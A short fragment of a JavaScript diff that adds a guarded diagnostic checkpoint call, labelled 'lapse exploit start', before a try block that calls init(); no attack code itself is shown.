+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('INIT', 'lapse exploit start');
+  }
 
   try {
     init();
